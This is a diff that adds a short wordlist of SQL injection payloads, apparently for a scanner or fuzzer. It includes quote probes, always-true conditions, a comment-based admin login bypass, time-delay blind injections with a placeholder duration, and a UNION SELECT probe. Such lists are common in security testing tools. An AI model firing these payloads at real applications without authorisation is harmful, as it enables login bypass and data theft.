@@ -1,0 +1,12 @@
+'
+"
+' OR '1'='1
+' OR 1=1-- 
+" OR "1"="1
+') OR ('1'='1
+1 OR 1=1
+' OR SLEEP(__TIME__)-- 
+1' AND SLEEP(__TIME__)-- 
+'; WAITFOR DELAY '0:0:__TIME__'-- 
+' UNION SELECT NULL-- 
+admin'-- 
